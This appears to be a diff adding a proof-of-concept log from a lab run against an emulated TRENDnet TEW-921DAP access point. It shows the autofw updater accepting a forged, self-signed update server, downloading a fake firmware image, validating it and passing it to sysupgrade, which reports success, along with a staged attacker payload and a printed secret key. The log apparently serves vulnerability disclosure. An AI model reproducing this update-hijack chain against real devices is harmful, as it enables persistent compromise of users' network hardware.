@@ -1,0 +1,92 @@
+@@POC-BEGIN
+ 03:02:07 up 1 min,  0 users,  load average: 2.14, 0.58, 0.19
+Linux TEW-921DAP 5.10.221 #0 SMP Mon Jul 15 22:25:54 2024 aarch64 GNU/Linux
+board_name=unknown model=linux,dummy-virt
+fw_hwid=921-IPQ6000-AP-200728-00 fw_version=2.17 fw_version_build=2.17B02
+autofw: enable=1 interval=3600 upgrade_fw_cmd=sysupgrade
+autofw default info_url=https://www.trendnet.com/autofw/TEW-921DAP/V1/firmware-info.txt
+autofw daemon running? -> 
+/proc/mtd -> dev:    size   erasesize  name;
+/etc/secret.key -> bellwether
+(mode_autofw: sysupgrade --test steps [1]-[6] were recorded in the first boot)
+
+===== [7] autofw: forged update server (HTTPS, self-signed certificate) =====
+/var/state before: drwxrwxrwx    2 root     root            60 Jun 17 03:01 /var/state
+ls: /tmp/autofw: No such file or directory
+info_url now: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+-- control: vendor GNU wget WITH certificate validation against the same server:
+Segmentation fault
+wget (validating) exit=139
+-- 7a. autofw remote check  (same command 'autofw start' runs every interval):
+sed: /var/state/autofw: No such file or directory
+autofw remote check exit=0 (lines: 1)
+-- forged info file as downloaded by the device:
+filename: TEW921DAP_FW9.99B99.bin
+date: 2026-12-28
+md5: c04853532cd9cd916cf774d9d425725c
+size: 34148741
+release notes: release-note.txt
+-- autofw remote info:
+[1;31mNew Firmware Available![0m
+FW Filename: TEW921DAP_FW9.99B99.bin
+FW Version: 9.99B99
+FW Date: 2026-12-28
+FW MD5: c04853532cd9cd916cf774d9d425725c
+FW Size: 34148741
+FW URL: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/TEW921DAP_FW9.99B99.bin
+ReleaseNote URL: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/release-note.txt
+Last Check Time: 91 (00:00:01 ago)
+-- 7b. autofw remote get_fw start (download of the 'new firmware'):
+exit=0
+PID: 3969
+Status: terminated
+Progress: 100%
+FW URL: https://192.168.10.2:18443/autofw/TEW-921DAP/V1/TEW921DAP_FW9.99B99.bin
+FW Path: /tmp/autofw/TEW921DAP_FW9.99B99.bin
+FW Validation: OK
+total 33364
+-rw-rw-rw-    1 root     root      34148741 Dec 28  2026 TEW921DAP_FW9.99B99.bin
+-rw-rw-rw-    1 root     root           136 Dec 28  2026 firmware-info.txt
+-rw-rw-rw-    1 root     root          3270 Jun 17 03:02 get_fw_progress
+-rw-rw-rw-    1 root     root           162 Dec 28  2026 release-note.txt
+device md5sum: c04853532cd9cd916cf774d9d425725c  /tmp/autofw/TEW921DAP_FW9.99B99.bin
+-- 7c. autofw upgrade_fw (instrumented: /lab/hook/sysupgrade logs argv, then runs the vendor
+        /sbin/sysupgrade with --test so the destructive flash stage is not entered):
+[hook] autofw invoked: sysupgrade /tmp/autofw/TEW921DAP_FW9.99B99.bin
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.000896 seconds, 3.3KB/s
+Warning: optional section "sbl1" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "sbl2" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "lkboot" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "ssd" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "tz" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "rpm" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+success
+[hook] vendor /sbin/sysupgrade --test exit=0
+autofw upgrade_fw exit=0
+attacker payload found in staged /tmp/u-boot-poc.bin: 1 line(s)
+-rw-------    1 root     root          1734 Jun 17 03:02 /tmp/script.bin
+-rw-------    1 root     root         65536 Jun 17 03:02 /tmp/u-boot-poc.bin
+-rw-------    1 root     root      34078720 Jun 17 03:02 /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin
+
+===== [8] uninstrumented: autofw upgrade_fw -> real /sbin/sysupgrade <attacker image> =====
+3+0 records in
+0+1 records out
+3 bytes (3B) copied, 0.000986 seconds, 3.0KB/s
+Warning: optional section "sbl1" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "sbl2" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "lkboot" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "ddr-unknown" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "ssd" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "tz" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+Warning: optional section "rpm" missing from "/tmp/autofw/TEW921DAP_FW9.99B99.bin". Continue...
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+success
+Cannot save config while running from ramdisk.
+Terminated
+autofw upgrade_fw exit=143
